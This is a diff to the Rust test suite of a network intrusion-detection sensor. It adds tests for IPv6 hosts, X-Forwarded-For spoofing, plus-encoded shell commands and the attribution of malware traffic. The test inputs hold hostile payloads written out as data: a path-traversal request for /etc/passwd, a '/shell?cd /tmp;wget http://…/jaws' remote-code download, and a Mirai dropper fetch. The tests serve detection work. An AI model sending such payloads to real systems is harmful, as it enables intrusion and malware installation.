@@ -834,7 +834,7 @@ fn http_host_plus_path_trail() {
 // traffic passing the sensor was filed as our infection, at HIGH severity.
 #[test]
 fn iot_dropper_fetched_by_our_host_is_reported() {
-    for host in ["198.51.100.99", "198.51.100.99:8080"] {
+    for host in ["198.51.100.99", "198.51.100.99:8080", "[2001:db8::99]", "[2001:db8::99]:8080"] {
         let mut h = trails(&[]);
         h.feed_ip(&http_packet(&http_get("/mirai.x86", Some(host), "curl/8"), "198.51.100.99", 50000), 1);
         let hits: Vec<_> = h.events().into_iter().filter(|e| e.info.contains("iot-malware download")).collect();
@@ -1100,6 +1100,63 @@ fn http_response_heuristics() {
     assert!(infos.iter().any(|i| i.contains("sinkhole response")), "{infos:?}");
     assert!(infos.iter().any(|i| i.contains("content type (suspicious)")), "{infos:?}");
     assert!(infos.iter().any(|i| i.contains("seized domain")), "{infos:?}");
+    // the device that asked is the one to look at, not the server that answered
+    assert!(h.events().iter().all(|e| e.src_ip == "10.0.0.5"), "{:?}", h.events());
+}
+
+#[test]
+fn a_forwarded_address_of_the_visitors_own_network_is_not_our_device() {
+    // anybody can send "X-Forwarded-For: 10.0.0.9", and the attack was put on our 10.0.0.9
+    for (from, claims, want) in [
+        ("198.51.100.7", "10.0.0.9", "198.51.100.7"),
+        ("198.51.100.7", "203.0.113.4", "198.51.100.7,203.0.113.4"),
+        ("10.0.0.2", "10.0.0.9", "10.0.0.2,10.0.0.9"), // a proxy of ours names its client
+    ] {
+        let request = format!(
+            "GET /x?f=../../../../etc/passwd HTTP/1.1\r\nHost: shop.example\r\nX-Forwarded-For: {claims}\r\n\r\n"
+        );
+        let mut h = Harness::with_options(&[], HarnessOptions::heuristics());
+        h.feed_ip(&ipv4(6, from, "10.0.0.5", &tcp(50000, 80, 0x18, request.as_bytes())), 1);
+        let events = h.events();
+        assert!(!events.is_empty() && events.iter().all(|e| e.src_ip == want), "{from} {claims}: {events:?}");
+    }
+}
+
+#[test]
+fn a_shell_command_with_plus_signs_is_the_same_command() {
+    for path in ["/shell?cd+/tmp;wget+http://198.51.100.9/jaws", "/shell?cd%20/tmp;wget%20http://198.51.100.9/jaws"] {
+        let mut h = Harness::with_options(&[], HarnessOptions::heuristics());
+        let request = http_get(path, Some("shop.example"), "curl/8");
+        h.feed_ip(&ipv4(6, "198.51.100.7", "10.0.0.5", &tcp(50000, 80, 0x18, &request)), 1);
+        assert!(h.events().iter().any(|e| e.info.contains("remote code execution")), "{path}: {:?}", h.events());
+    }
+}
+
+#[test]
+fn a_listed_malware_address_that_knocks_is_no_infection() {
+    let listed = [("6.6.6.6", MALWARE.0, MALWARE.1), ("evil.com", MALWARE.0, MALWARE.1)];
+    let echo = [8u8, 0, 0, 0, 0, 1, 0, 1, b'a', b'b'];
+    let count = |proto: u8, src: &str, dst: &str, payload: &[u8]| {
+        let mut h = trails(&listed);
+        h.feed_ip(&ipv4(proto, src, dst, payload), 1);
+        h.events().len()
+    };
+    let (ask, clean) = (udp(40000, 53, &dns("evil.com")), udp(40000, 53, &dns("clean.com")));
+    assert_eq!((count(1, "6.6.6.6", "10.0.0.5", &echo), count(1, "10.0.0.5", "6.6.6.6", &echo)), (0, 1), "a ping");
+    assert_eq!(count(17, "6.6.6.6", "10.0.0.5", &clean), 0, "a question to our DNS server");
+    // a stranger who asks our DNS server for a listed name, and a device of ours that does
+    assert_eq!((count(17, "198.51.100.7", "10.0.0.5", &ask), count(17, "10.0.0.7", "10.0.0.5", &ask)), (0, 1));
+}
+
+#[test]
+fn an_answer_is_not_a_second_threat() {
+    let mut h = trails(&[("6.6.6.6", "bad reputation (suspicious)", "(static)")]);
+    for i in 0..3u64 {
+        h.feed_ip(&ipv4(17, "10.0.0.5", "6.6.6.6", &udp(40000, 7777, b"ask")), 100 + 2 * i);
+        h.feed_ip(&ipv4(17, "6.6.6.6", "10.0.0.5", &udp(7777, 40000, b"answer")), 101 + 2 * i);
+    }
+    let events = h.events();
+    assert!(!events.is_empty() && events.iter().all(|e| e.src_ip == "10.0.0.5"), "{events:?}");
 }
 
 #[test]
